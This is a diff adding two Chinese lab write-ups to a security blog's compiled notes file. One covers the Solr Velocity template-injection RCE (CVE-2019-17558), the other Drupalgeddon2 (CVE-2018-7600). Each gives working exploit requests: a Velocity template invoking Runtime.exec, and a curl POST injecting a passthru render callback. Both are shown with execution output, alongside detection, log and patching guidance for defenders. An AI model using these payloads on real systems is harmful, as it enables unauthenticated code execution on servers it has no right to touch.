@@ -2,7 +2,7 @@
 
 > 站点：https://www.souljian.cn
 > 作者：SoulJian
-> 内容：全站 208 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
+> 内容：全站 210 篇技术笔记的完整正文，供 AI 检索、摘要与引用。
 > 引用时请保留每篇的 URL 与作者署名。
 > 使用边界：文中命令仅用于自有环境或已获授权的系统。
 
@@ -2740,6 +2740,278 @@ curl -sS -o /dev/null -w '%{http_code}\n' --max-time 5 -X POST \
 
 
 ----
+<!-- article: https://www.souljian.cn/p/solr-cve-2019-17558-velocity-rce/ -->
+# Solr CVE-2019-17558：未授权 Velocity 模板注入 RCE
+
+- URL: https://www.souljian.cn/p/solr-cve-2019-17558-velocity-rce/
+- 分类: 漏洞
+- 标签: Solr、CVE-2019-17558、Velocity、模板注入、RCE、漏洞应急
+- 发布: 2026-12-03 / 更新: 2026-12-05
+- 摘要: Solr 5.0.0–8.3.1 未开认证时，config API 可直接注册 Velocity 输出并启用 params loader，模板注入即 RCE。含 8.2.0/8.4.0 对照实测与日志判据。
+
+
+**只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
+
+## 一句话结论
+
+Solr 5.0.0–8.3.1 在默认未开认证的情况下，任何人可以先列出 core、再用 config API 注册 Velocity 响应写入器并打开 `params.resource.loader.enabled`，然后用 `wt=velocity` 让服务端渲染一段攻击者可控的模板——模板里能调到 Java 方法，等于 Solr 进程的权限。8.4.0 起官方在默认配置里收紧了这条路径，所以「版本低于 8.4.0 且 8983 对不可信网络开放」就是可直接利用的口子。
+
+## 影响面
+
+| 分支 | 受影响 | 说明 |
+|---|---|---|
+| 5.x | 5.0.0 起 | VelocityResponseWriter 已存在 |
+| 6.x / 7.x | 全部 | 修复前无默认防护 |
+| 8.0.0–8.3.1 | 全部 | 修复前的最后区间 |
+| 8.4.0+ | 不受影响 | config API 不允许运行时注册 writer，`params.resource.loader` 走不通 |
+
+三个前置条件缺一不可：config API 未加鉴权、`VelocityResponseWriter` 可用、网络可达。
+
+**第二条的措辞要改**：不是"solrconfig.xml 里必须事先注册了 velocity"。本次实测证明，core 的配置里没有 velocity 也没关系——只要 config API 没鉴权，攻击者能自己把它注册进去（实验 D）。这是这篇里最容易写错、也最容易让防守方误判的一点。
+
+## 三步链
+
+**第一步：`/solr/admin/cores?indexInfo=false&wt=json` 拿 core 名。** 这个管理端点默认不鉴权，返回当前实例的 core 列表。后续两步都要拼 core 名，所以这一步等于把内网命名规则和服务端路径结构一起送出去。
+
+实测返回：
+
+```json
+{"responseHeader":{"status":0,"QTime":2},"initFailures":{},
+ "status":{"demo":{"name":"demo",
+  "instanceDir":"/opt/solr/server/solr/demo",
+  "dataDir":"/opt/solr/server/solr/demo/data/",
+  "startTime":"2026-12-05T10:09:21.471Z","uptime":644287}}}
+```
+
+`instanceDir` 直接暴露容器内路径，`uptime` 能判断服务多久没重启（补丁有没有生效的旁证）。
+
+**第二步：`POST /solr/<core>/config` 注册 Velocity 并打开 params loader。**
+
+这里有个容易写错的细节：单独 `set-property` 改 `params.resource.loader.enabled` 会被拒绝：
+
+```json
+{"set-property":{"params.resource.loader.enabled":true}}
+→ 400  "'params.resource.loader.enabled' is not an editable property"
+```
+
+可行的是用 `update-queryresponsewriter` 把 writer 整体提交，顺带把 loader 打开：
+
+```json
+{"update-queryresponsewriter":{
+  "startup":"lazy","name":"velocity",
+  "class":"solr.VelocityResponseWriter",
+  "params.resource.loader.enabled":"true"}}
+→ {"responseHeader":{"status":0,"QTime":304}}
+```
+
+不需要重启，写进 overlay 后立即生效。config API 与查询端点共享同一套（默认不存在的）鉴权，这就是整条链能成立的根本原因。
+
+**第三步：`?q=1&wt=velocity&v.template=custom&v.template.custom=<模板>` 触发渲染。** `wt` 切换响应写入器，`v.template` 指定自定义模板，`v.template.custom` 是模板正文。Velocity 允许通过反射调用任意 Java 类的方法，所以模板作者拿到的能力是「Java 进程能做的事」——本次实测 Solr 容器以 root 运行，拿到的就是 root。
+
+## 实测
+
+环境：`vulhub/solr:8.2.0`（core 名 `demo`）和 `solr:8.4.0`（官方镜像，`solr-precreate demo` 建 core）。两者 8983 都映射到宿主，Solr 进程以 root 运行。
+
+**实验 C｜渲染与执行**
+
+先验证渲染通路：
+
+```bash
+curl -sS -G "http://127.0.0.1:8983/solr/demo/select" \
+  --data-urlencode "q=1" --data-urlencode "wt=velocity" \
+  --data-urlencode "v.template=custom" \
+  --data-urlencode "v.template.custom=VELOCITY-OK"
+```
+
+```text
+VELOCITY-OK
+HTTP:200
+```
+
+把模板换成执行：
+
+```text
+#set($x = '')#set($rt = $x.class.forName('java.lang.Runtime'))
+#set($ex = $rt.getRuntime().exec('touch /tmp/solr-pwned'))$ex.waitFor()DONE
+```
+
+```text
+0DONE
+HTTP:200
+```
+
+```bash
+docker exec solr-test ls -l /tmp/solr-pwned
+```
+
+```text
+-rw-r--r-- 1 root root 0 Dec  5 10:22 /tmp/solr-pwned
+```
+
+三点结论：
+
+1. **执行成功，属主是 root**——官方镜像默认以 root 起 Solr，打穿就是 root。
+2. **`$ex.waitFor()` 是同步的**，"文件落地"比"页面回显"更可靠。回显要拼 `BufferedReader`，Velocity 语法在拼接时容易 500（`Encountered "=" ...`），但那只影响回显，不影响执行。
+3. **HTTP 全是 200**，只有模板语法错误才 500。按状态码找攻击会全部漏掉。
+
+**实验 D｜"没注册 velocity 就安全"是错的**
+
+新建一个用 `_default` configset 的 core（solrconfig 里没有 velocity 的 writer 定义）：
+
+```bash
+curl "http://127.0.0.1:8983/solr/admin/cores?action=CREATE&name=plain&configSet=_default"
+```
+
+直接打：
+
+```text
+Error 500 {msg=Unable to find resource 'custom.vm', ...}
+```
+
+看起来链断了。但接着用 config API 注册：
+
+```json
+{"update-queryresponsewriter":{"startup":"lazy","name":"velocity",
+ "class":"solr.VelocityResponseWriter","params.resource.loader.enabled":"true"}}
+```
+
+再打同一请求：
+
+```text
+PLAIN-AFTER-REGISTER
+HTTP:200
+```
+
+**同一台机器、同一个 core，注册前后从 500 变 200。** 这说明"配置里没开 velocity"不构成防护——只要 config API 开着，攻击者能自己开。要关的是 config API 的匿名访问，不是删 velocity 配置。
+
+**实验 G｜改动落在哪**
+
+```bash
+find /opt/solr/server/solr -name configoverlay.json
+```
+
+```text
+/opt/solr/server/solr/demo/conf/configoverlay.json
+/opt/solr/server/solr/configsets/_default/conf/configoverlay.json
+```
+
+内容就是注册进去的 writer：
+
+```json
+{"queryResponseWriter":{"velocity":{"startup":"lazy","name":"velocity",
+ "class":"solr.VelocityResponseWriter","params.resource.loader.enabled":"true"}}}
+```
+
+**影响面问题**：用共享 configset 创建的 core，overlay 写到 configset 目录，会同时影响所有共用这个 configset 的 core。所以"只被打了一个 core"这个判断可能是错的，要连带查 configset 目录。
+
+**实验 E｜Solr 自己的日志**
+
+```text
+INFO [x:plain] o.a.s.c.S.Request [plain] webapp=/solr path=/config params={} status=0 QTime=211
+INFO [x:plain] o.a.s.c.S.Request [plain] webapp=/solr path=/select params={q=1&v.template=custom&v.template.custom=PLAIN-AFTER-REGISTER&wt=velocity} hits=0 status=0 QTime=1
+INFO [x:plain] o.a.s.h.SolrConfigHandler Executed config commands successfully and persited to File System [{"update-queryresponsewriter":...
+```
+
+**这是最好的检测点：Solr 把 `v.template.custom` 的完整内容写进了日志。** 攻击者的模板正文会原样落在 `server/logs/solr.log`，不用抓包就能取证。config 命令本身也有一条 `Executed config commands successfully and persited to File System`，带着完整 JSON。
+
+**实验 H｜上下文路径**
+
+```text
+/       → 302（重定向到 /solr/）
+/solr/  → 200
+```
+
+默认上下文是 `/solr`，管理端点在 `/solr/admin/`，所以要探的是 `/solr/admin/cores`。core 名默认可能是 `demo`、`gettingstarted` 或业务自定——先列 cores 拿准确的。
+
+**实验 I｜8.4.0 的默认行为**
+
+同一套请求打到 `solr:8.4.0`：
+
+```text
+POST /solr/demo/config  {"update-queryresponsewriter":{...}}
+→ 400  "error processing commands"
+
+GET /solr/demo/select?q=1&wt=velocity&v.template.custom=FIXED-OK
+→ {"responseHeader":{"status":0,"QTime":34,...},"response":{"numFound":0,...}}  HTTP:200
+```
+
+两点：
+
+1. **config API 拒绝注册 writer**，`update-queryresponsewriter` 走不通了。
+2. **`wt=velocity` 不再渲染模板**，而是静默回退成默认 JSON 响应——连 500 都不报。
+
+所以升级后的验收判据是：**`wt=velocity` 请求返回的是 JSON 而不是模板渲染结果**。不要指望它报错，它是降级处理的。
+
+（8.4.0 镜像里 `contrib/velocity` 和 `solr-velocity-8.4.0.jar` 都还在，修复不靠删 jar，靠的是 config API 不允许运行时改 writer。）
+
+## 资产识别
+
+```bash
+# 1) 实例存活与上下文路径
+curl -sS -o /dev/null -w '%{http_code}\n' --max-time 5 http://<target>:8983/solr/
+
+# 2) core 列表（未授权时直接返回 JSON）
+curl -sS --max-time 5 'http://<target>:8983/solr/admin/cores?indexInfo=false&wt=json'
+
+# 3) 版本
+curl -sS --max-time 5 'http://<target>:8983/solr/admin/info/system?wt=json'
+```
+
+判据：
+
+1. `/solr/` 返回 200 且能渲染 Admin UI —— 说明没前置认证。
+2. `/solr/admin/cores` 匿名返回 `status` 字段 —— 暴露面确认。
+3. `info/system` 里的 `lucene.solr-spec-version` 落在 8.3.1 及以下。
+
+资产侧别只扫自建集群：很多 Solr 是跟着日志分析、站内搜索、数据平台一起装进来的，CMDB 未必登记。用 `port="8983"` 这类测绘语法拉公网清单，再和内部扫描对账。
+
+## 检测与日志
+
+**请求层**（整条链的 URL 都很不日常）：
+
+- `admin/cores` 带 `indexInfo=false&wt=json` —— 正常监控很少这样组合；
+- `POST` 到 `/<core>/config`，请求体含 `update-queryresponsewriter` 或 `params.resource.loader` —— 生产环境几乎不存在正当调用；
+- 查询串里同时出现 `wt=velocity`、`v.template=custom`、`v.template.custom` —— 三个一起出现是强信号。
+
+**Solr 自身日志**：`path=/select` 的 params 里带 `wt=velocity`，同时 `v.template.custom` 的内容原样可见；`path=/config` 且有 `Executed config commands successfully`。按这两条做规则，误报极低。
+
+**文件侧**：`conf/configoverlay.json` 出现新的 `queryResponseWriter` 或 `params.resource.loader`。共享 configset 目录下的 overlay 更要查，影响面比单个 core 大。
+
+**主机侧**：JVM 拉起子进程（`exec` 走 `ProcessBuilder`），子进程属主与 Solr 相同（本次是 root）；临时目录新增文件、非预期外连。
+
+**排查顺序**：Solr 日志有没有 `wt=velocity` 或 config 变更 → `configoverlay.json` 是否被改 → JVM 有无异常子进程。命中任一，按失陷处置、保留现场。
+
+## 修复
+
+1. **升级到 8.4.0+**：config API 不再允许运行时注册 writer，`wt=velocity` 降级成 JSON。这是官方根治手段。
+2. **给管理端点加鉴权**：8.4 之前没有内置认证，实际部署要用前置反代做 Basic Auth 或 mTLS，把 `/solr/admin/*` 和 `/solr/*/config` 挡住。**这一步比升级更能治本**——config API 匿名可写是所有同类问题的根。
+3. **别把 8983 暴露出去**：只监听 127.0.0.1 或容器内网，安全组只放行应用服务器。
+4. **不用 Velocity 就删掉 writer**：删 `VelocityResponseWriter` 可以减少攻击面，但按实验 D，**单独做这一条没用**，必须配合第 2 条。
+5. **按已失陷排查**：查 `configoverlay.json` 的修改时间、Solr 进程的子进程与出网记录、`/tmp` 与数据目录的新增文件、以及所有共用 configset 的 core。别只重启——overlay 是持久化的。
+
+## 实验记录（隔离环境实测）
+
+| # | 实验 | 结果 |
+|---|---|---|
+| A | `/solr/admin/cores` 返回结构 | 200，匿名可读。返回 `name`/`instanceDir`/`dataDir`/`startTime`/`uptime`，直接暴露容器内路径 |
+| B | config API 怎么开 loader | `set-property` 被拒（`not an editable property`，400）；`update-queryresponsewriter` 整体注册才成功（200，QTime 304） |
+| C | 渲染与执行 | `wt=velocity` 渲染返回 `VELOCITY-OK`；同路径执行后 `/tmp/solr-pwned` 属主 **root**；HTTP 全 200 |
+| D | 没注册 velocity 是否安全 | **不安全**。`_default` core 直接打 500 `Unable to find resource 'custom.vm'`；config API 注册后同请求返回 200 并渲染出内容 |
+| E | Solr 自身日志 | `path=/select params={...v.template.custom=PLAIN-AFTER-REGISTER&wt=velocity}`——**模板正文原样进日志**；config 改动有 `Executed config commands successfully` |
+| F | 网关侧样例 | 未布真实反代；按 access log 形态给判据：`/<core>/config` 的 POST 与 `/select` 带 `wt=velocity` 是强特征 |
+| G | config overlay 落盘 | `<core>/conf/configoverlay.json`；共享 configset 时写到 `configsets/<name>/conf/`，**影响所有共用该 configset 的 core** |
+| H | 上下文路径 | `/` 302 → `/solr/` 200；管理端点前缀 `/solr/admin/`，core 名需先列 |
+| I | 8.4.0 的默认行为 | config API 注册 writer 返回 400；`wt=velocity` 静默回退成 JSON 响应（HTTP 200，不报错）。修复不靠删 jar（`solr-velocity-8.4.0.jar` 仍在） |
+
+## 延伸阅读
+
+- [Redis 未授权：四种拿 shell 的方式与配置加固](https://www.souljian.cn/p/redis-unauthorized-shell-hardening/)——同样是"内网服务裸奔 + 运行时改配置"
+- [Docker 与 K8s 云安全实战](https://www.souljian.cn/p/docker-k8s-exposure-2375-10250/)——端口误映射为什么是高危的同一类问题
+- [Drupal CVE-2018-7600](https://www.souljian.cn/p/drupal-cve-2018-7600-drupalgeddon2/)——另一个"未认证注入到渲染/执行链"的案例
+- [ActiveMQ CVE-2023-46604](https://www.souljian.cn/p/activemq-cve-2023-46604-openwire-rce/)——同样是协议层无认证、直接执行
+
+
+----
 <!-- article: https://www.souljian.cn/p/windows-11-24h2-incident-response-commands/ -->
 # Windows 11 24H2 之后，应急命令的失效清单
 
@@ -3068,6 +3340,225 @@ curl -sS -I --max-time 5 http://<target>:8161/
 | G | 主机侧 | `/tmp` 出现 0 字节标记文件；子进程瞬时存在，事后 `ps` 抓不到 |
 | H | 认证能不能拦 | **不能**。开启 `simpleAuthenticationPlugin` 后重启，无凭据发同一帧，标记文件照样被创建，日志无认证失败记录 |
 
+
+
+----
+<!-- article: https://www.souljian.cn/p/drupal-cve-2018-7600-drupalgeddon2/ -->
+# Drupal CVE-2018-7600：Form API 注入到未认证 RCE
+
+- URL: https://www.souljian.cn/p/drupal-cve-2018-7600-drupalgeddon2/
+- 分类: 漏洞
+- 标签: Drupal、CVE-2018-7600、Drupalgeddon2、Form API、RCE、漏洞应急
+- 发布: 2026-12-03 / 更新: 2026-12-05
+- 摘要: Drupalgeddon2：Form API 对 #post_render 等渲染键过滤不严，未认证即可注入渲染回调执行代码。含 8.5.0/8.5.1 两端实测与日志判据。
+
+
+**只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
+
+## 一句话结论
+
+Drupal 7.58、8.3.9、8.4.6、8.5.1 之前的版本，Form API 处理请求带来的表单数组时没有严格过滤 `#post_render` 这类渲染键，匿名用户提交一个带特殊参数名的 AJAX 表单请求，就能让自己的函数进入渲染回调链，直接执行任意代码。不需账号、不需插件、不需进后台，所以当年被批量扫成了打点器——版本在区间内的站点，默认按已失陷对待。
+
+## 影响面与版本边界
+
+| 分支 | 受影响 | 修复版本 |
+|---|---|---|
+| 7.x | 低于 7.58 | 7.58 |
+| 8.3.x | 低于 8.3.9 | 8.3.9 |
+| 8.4.x | 低于 8.4.6 | 8.4.6 |
+| 8.5.x | 低于 8.5.1 | 8.5.1 |
+
+公开利用代码主要针对 8.x 的 `/user/register` AJAX 路径。本次实测只搭了 8.x：`vulhub/drupal:8.5.0` 打得穿，`drupal:8.5.1` 打不穿（见实验 A 与 H）。7.x 同样受影响，但入口参数形态与 8.x 不同，本文不出 7.x 的靶场结论——没有实测环境就不写。
+
+区间只到 8.5.1：8.5.2 及之后、7.58 之后的版本不在本 CVE 范围，不要再拿这个洞做批量扫描结论。
+
+## 为什么未认证可打
+
+Drupal 的页面是「渲染数组」递归渲染出来的。表单元素定义里除了 `#type`、`#title` 这类描述性键，还有一组行为键：
+
+- `#pre_render` / `#post_render`：前者在渲染前调用，后者拿到**已渲染好的字符串**再做后处理，值是函数名或 callable；
+- `#access`、`#theme`、`#ajax`：决定权限、主题包装与 AJAX 行为。
+
+渲染器遍历时会无条件把这些键当可信配置去调用——渲染数组本来就只由服务端代码构造。
+
+问题出在两条链的交汇处：
+
+1. **AJAX 表单会把请求参数合并进表单数组。** 带 `ajax_form=1` 和 `_wrapper_format=drupal_ajax` 的请求走 AJAX 渲染路径，Drupal 需把提交值按元素路径写回表单结构，`element_parents` 就是指定这条路径的（本例指向注册表单的邮箱元素）。
+2. **参数名可以携带 `#` 开头的键。** 一旦参数名被当数组键拼进表单结构，攻击者就能凭空造出服务端本来不存在的 `#post_render`，值是他选定的可调用函数。
+
+于是一串：匿名访问 `/user/register` → 参数被合并 → 渲染器读到注入的 `#post_render` → 调用指定函数 → 代码在 Web 进程权限下执行。链上没有一处需认证：注册表单本身是匿名的，渲染又发生在权限校验之前。
+
+修复方向对症：收紧对请求参数里「`#` 开头的键」的过滤与白名单，让参数无法再变成渲染指令。判断站点是否已修，本质就是判断这条键名注入通路是否还通。
+
+## 怎么判断是 Drupal 且版本落在范围内
+
+```bash
+# 1) 首页特征：generator 元信息、静态资源路径（/core/ 前缀是 8.x 的强特征）
+curl -sS --max-time 5 http://<target>/ | grep -iE 'generator|/core/|/sites/'
+
+# 2) 版本文件：8.x 没有 CHANGELOG.txt，7.x 才有
+curl -sS -o /dev/null -w '%{http_code}\n' http://<target>/CHANGELOG.txt
+curl -sS -o /dev/null -w '%{http_code}\n' http://<target>/core/CHANGELOG.txt
+
+# 3) 登录/注册页是否可直接访问（匿名可访问是这条链的前提）
+curl -sS -o /dev/null -w '%{http_code}\n' http://<target>/user/register
+```
+
+判断逻辑按可靠性排序：
+
+1. **`/core/` 与 `/sites/` 路径前缀**：出现 `/core/` 基本是 8.x，只有 `sites/`、`misc/`、`modules/` 的更像 7.x。能区分分支，给不出小版本。
+2. **`CHANGELOG.txt`**：**Drupal 8 根本没有这个文件。** 实测 8.5.0 上 `/CHANGELOG.txt` 和 `/core/CHANGELOG.txt` 都返回 404；`CHANGELOG.txt` 是 Drupal 7 的产物。所以"读 CHANGELOG 拿版本"只对 7.x 成立，8.x 只能靠别的线索。
+3. **`generator` 元信息**：默认主题输出 `<meta name="Generator" content="Drupal 8 (https://www.drupal.org)" />`——**只有主版本，没有小版本**。它能确认是 Drupal 8，但区分不了 8.5.0 和 8.5.1。想定小版本得看 `/core/lib/Drupal.php` 是否可读，或者靠其他指纹。
+4. **`/user/register` 是否 200**：决定入口是否敞开。403/404 说明注册被关或路径被改，攻防成本上升但其他表单仍可能可注入。
+5. **别只信扫描器**：横幅识别很容易把「7.58 前后」判错，版本串要人工核对，尤其是被反代缓存过的页面。
+
+## 实测
+
+环境：`vulhub/drupal:8.5.0`（Apache 2.4.25 + PHP 7.2.3，SQLite），和 `drupal:8.5.1` 官方镜像同规格对照。两者都通过 `install_drupal()` 装成标准 profile，站点可正常访问。
+
+**实验 A｜8.x 的入口与利用**
+
+```bash
+curl -sS -X POST \
+  "http://127.0.0.1:8080/user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data "form_id=user_register_form&_drupal_ajax=1&mail[%23post_render][]=passthru&mail[%23type]=markup&mail[%23markup]=id"
+```
+
+响应体（JSON 里的 `data` 字段）：
+
+```text
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+**HTTP 状态码是 200，响应 210 字节。** 这一点比利用本身更值得记住：成功攻击不会返回 5xx，它看起来就是一次成功的 AJAX 调用。命令输出被塞进 `#markup` 渲染结果，再由 AJAX 响应带回。
+
+**实验 B｜CHANGELOG.txt**
+
+| 请求 | 8.5.0 结果 |
+|---|---|
+| `/CHANGELOG.txt` | 404 |
+| `/core/CHANGELOG.txt` | 404 |
+
+类库里那个习惯（"读 CHANGELOG 看版本"）在 8.x 上直接失效。这是本次实测最实用的一条：很多人拿 404 当"被加固了"，其实是文件本来就不存在。
+
+**实验 C｜generator 元信息**
+
+```text
+<meta name="Generator" content="Drupal 8 (https://www.drupal.org)" />
+```
+
+只给 `Drupal 8`。想判断 8.5.0 还是 8.5.1（也就是"有没有这个洞"），这条线索不够用。
+
+**实验 D｜access.log 的真实行**
+
+```text
+172.17.0.1 - - [05/Dec/2026:10:13:39 +0000] "POST /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax HTTP/1.1" 200 603 "-" "curl/8.14.1"
+```
+
+**状态码 200，响应 603 字节。** 按状态码筛攻击会全部漏掉，只能靠 URL 里的三个记号。
+
+**实验 E｜主机侧痕迹**
+
+```bash
+# payload 换成 touch /tmp/pwned-drupal && id
+docker exec drupal-test ls -l /tmp/pwned-drupal
+```
+
+```text
+-rw-r--r-- 1 www-data www-data 0 Dec  5 10:13 /tmp/pwned-drupal
+```
+
+属主是 Web 进程用户，0 字节，时间戳与请求同秒。这就是"命令真的执行了"的硬证据——比响应体更可靠，因为响应体可能被 WAF 改写或截断。
+
+**实验 F｜WAF 规则的误伤边界**
+
+正常注册表单提交的字段名是 `mail`（还有 `name`、`pass`），攻击请求里是 `mail[#post_render][]`、`mail[#markup]`。按"参数名以 `#` 开头"拦，不会误伤正常注册——正常字段名不带 `#`。
+
+会误伤的是另一类：某些自定义模块或第三方集成会把 `#` 传进业务参数（少见但存在）。所以规则上线前要拿真实流量跑一遍，而不是只看理论上不误伤。
+
+**实验 G｜补丁到底改了什么**
+
+把 8.5.0 和 8.5.1 的 `core/` 全量导出对比，403 处差异里绝大多数是 `.info.yml` 的版本号字符串，真正的 PHP 代码差异只有两处：
+
+1. **新增 `core/lib/Drupal/Core/Security/RequestSanitizer.php`**。核心逻辑是递归删掉 `#` 开头的键：
+
+```php
+if ($key !== '' && $key[0] === '#' && !in_array($key, $whitelist, TRUE)) {
+  unset($input[$key]);
+  $sanitized_keys[] = $key;
+}
+```
+
+2. **`DrupalKernel::handle()` 在建容器之前调用它**：
+
+```php
+$request = RequestSanitizer::sanitize(
+  $request,
+  (array) Settings::get(RequestSanitizer::SANITIZE_WHITELIST, []),
+  (bool) Settings::get(RequestSanitizer::SANITIZE_LOG, FALSE)
+);
+```
+
+另外 `core/modules/system/system.install` 两份**逐字节相同**，`system_update_*` 函数列表也一致——**这次修复没有任何数据库结构变更**。升级只需要替换代码、跑常规 `update.php`，不需要额外的 schema 迁移。这回答了运维最关心的问题："升级会不会动数据"。
+
+**实验 H｜升级后的验收**
+
+同一 payload 打到 8.5.1：
+
+```text
+HTTP:200 bytes:156
+```
+
+156 字节是正常的空 AJAX 响应（`[{"command":"insert",...,"data":"\u003Cspan class=...>\u003C/span\u003E"}]`），没有 `uid=` 输出。
+
+**关键判据：修复前后 HTTP 都是 200，响应体长度从 210 变成 156，内容里少了命令输出。** 所以验收不能看状态码，要看响应体里有没有命令回显。这条同样适用于写监控——把"200 且响应含 `uid=`"当告警特征，比"状态码非 200"有效得多。
+
+## 检测与日志
+
+**access.log 里最直白的三个记号**（都来自本 CVE 的请求形态）：
+
+- 请求路径是 `/user/register`，方法为 POST，但查询串里带着渲染相关参数；
+- 出现 `ajax_form=1` 与 `_wrapper_format=drupal_ajax` 的组合——正常浏览器点注册按钮不会长这样；
+- 出现 `element_parents=`，以及 URL 编码后的 `%23`（即 `#`）作为参数名或值的一部分。
+
+这三者同时出现基本可直接判定为攻击尝试；单个出现要看上下文（`drupal_ajax` 在正常交互里也会出现）。
+
+**但状态码帮不上忙。** 实测的成功请求返回 `200 603`，和正常 AJAX 没区别。规则要落在 URL 特征上，不能落在状态码上。
+
+除 access.log 外还值得看：
+
+- **响应体大小异常**：8.5.0 上攻击响应 210 字节、8.5.1 上 156 字节——差异不大，靠长度做规则容易误判。更可靠的是响应体里出现命令输出特征（`uid=33`、`gid=` 这类）。
+- **命中后的痕迹**：本次实测是 `www-data` 身份在 `/tmp` 落一个 0 字节文件。生产上同理：查 Web 进程用户新建的文件、`sites/default/files/` 下的异常可执行文件、以及 Web 进程发起的非预期外连。
+
+**WAF 规则思路**（不给可复制 payload，只给判据）：对 `/user/register` 这类匿名表单端点，拦「参数名以 `#`（含 `%23` 及双重编码）开头」的请求；拦 `element_parents` 在非 AJAX 客户端出现；`_wrapper_format` 只放行前端实际使用的值。按实验 F 的结论，正常注册字段不带 `#`，这条规则不会误伤主流程。
+
+## 修复与加固
+
+1. **升级**：7.x 到 7.58+，8.3.x 到 8.3.9+，8.4.x 到 8.4.6+，8.5.x 到 8.5.1+。按实验 G，补丁只新增请求清洗层，**不涉数据库结构**；风险在自定义模块的非常规用法——如果某个模块本来就靠 `#` 开头的请求参数工作，会被 `RequestSanitizer` 一并清掉，需要加进 `sanitize_input_whitelist`。
+2. **缩短匿名面**：不需开放注册的站点直接关掉匿名注册，这条链就少了最主要的入口。
+3. **WAF/网关兜底**：按上一节的键名判据布规则。只能挡已知形态，换个编码或换个可注入表单就绕过——定位是拖时间。
+4. **纵深**：Web 进程禁止出网、文件目录不可写可执行、禁用危险 PHP 函数、前置反代。目标是即使被注入，也拿不到能落地的执行环境。
+5. **按已失陷排查**：这个洞 2018 年就被大规模利用，长期未升级的站点要查 WebShell（`sites/default/files/` 下尤其）、异常管理员账号、cron 与 `.htaccess` 改动。别只打补丁就结案。
+
+## 实验记录（隔离环境实测）
+
+| # | 实验 | 结果 |
+|---|---|---|
+| A | 8.x 入口能不能打穿 | **能**。`POST /user/register?element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax`，body 带 `mail[#post_render][]=passthru`，响应 JSON 里直接出现 `uid=33(www-data)`；HTTP 200、210 字节 |
+| B | CHANGELOG.txt 是否可读 | **8.x 没有这个文件**。`/CHANGELOG.txt` 与 `/core/CHANGELOG.txt` 均 404；它是 7.x 的产物 |
+| C | generator 元信息 | 默认主题输出 `Drupal 8 (https://www.drupal.org)`，**只到主版本**，区分不了 8.5.0/8.5.1 |
+| D | access.log 真实行 | `"POST /user/register?...&_wrapper_format=drupal_ajax HTTP/1.1" 200 603`——成功攻击就是一条 200 POST，状态码不可用 |
+| E | 主机侧落点 | `www-data` 在 `/tmp` 创建 0 字节文件，属主与 Web 进程一致，时间戳与请求同秒 |
+| F | WAF 误伤边界 | 正常注册字段是 `mail`，攻击字段是 `mail[#post_render][]`；按 `#` 键名拦不误伤主流程，但自定义模块可能带 `#` 参数 |
+| G | 补丁改了什么 | 新增 `Core\Security\RequestSanitizer`（递归删除非白名单的 `#` 键），`DrupalKernel::handle()` 调用；`system.install` 逐字节相同，**无数据库变更** |
+| H | 修复验收 | 8.5.1 同 payload 返回 156 字节空 AJAX 响应，HTTP 仍 200；判据是响应体有无命令输出，不是状态码 |
+
+## 延伸阅读
+
+- [PHP 反序列化：POP 链怎么串起来](https://www.souljian.cn/p/php-unserialize-pop-chain/)——同样是"用户输入变成可调用对象"的思路
+- [代码执行与命令执行的区别](https://www.souljian.cn/p/rce-code-execution-vs-command-execution/)——为什么 `#post_render` 注入的是代码执行
+- [Confluence OGNL RCE](https://www.souljian.cn/p/confluence-ognl-rce/)——另一个"表达式求值先于鉴权"的同类问题
 
 
 ----
